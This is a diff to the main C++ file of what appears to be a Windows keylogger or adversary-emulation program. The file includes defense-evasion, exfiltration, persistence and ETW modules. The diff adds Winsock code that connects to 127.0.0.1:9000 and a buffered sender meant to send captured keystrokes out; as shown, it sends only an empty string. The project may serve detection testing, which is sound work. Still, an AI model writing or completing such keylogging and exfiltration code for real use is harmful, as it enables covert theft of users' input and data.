@@ -3,6 +3,8 @@
 #include <iostream>
 #include "./defenseEvasion/evasion.h"
 #include "./exfiltration/exfil.h"
+#include "./exfiltration/buffered_sender.h"
+#include "./exfiltration/winsockClient.h"
 #include "./persistence/persist.h"
 #include "./etw/session.h"
 
@@ -90,8 +92,24 @@ int main() {
 	// Keylog Time - grabs user's keyboard input
 	OutputDebugStringW(L"[KD - HARMDS] Now logging keyboard input (T?????)");
 
-	// Send information to ????
-	OutputDebugStringW(L"[KD - HARMDS] Sending information via ??? to ??? (T????)\n");
+	// Send information to out
+	OutputDebugStringW(L"[KD - HARMDS] Attempting to send information via WinSock to an IP (T????)\n");
+  // Exfil with Winsock
+	if (!InitializeWinsockClient("127.0.0.1", 9000)) {
+		return 1;
+	}
+
+	// 1. Create BufferedSender (bytes, timeout_in_ms)
+	BufferedSender sender(64, 3000);
+	sender.StartAutoFlush(100); // Checks timeout every 100 ms, sends when timeout
+
+	// 2. Add character or string
+	sender.AddDataToSend("");
+
+	// 3. Clean up and shutdown
+	sender.StopAutoFlush();
+	sender.FlushRemaining();
+	CloseWinsockClient();
 
 	// text. 
 	OutputDebugStringW(L"[KD - HARMDS] XXX\n");
@@ -100,7 +118,8 @@ int main() {
 	// Shutdown sequence //
 	///////////////////////
 
-	if (etwThread.joinable()) { etwThread.join(); } // Add one of these for each thread you make if you do not call join before the shutdown sequence.
+	// Shutdown sequence
+  if (etwThread.joinable()) { etwThread.join(); } // Add one of these for each thread you make if you do not call join before the shutdown sequence.
 	StopEtwSession();
 	CloseHandle(hMutex);
 	OutputDebugStringW(L"[KD - HARMDS] Program is terminating\n");
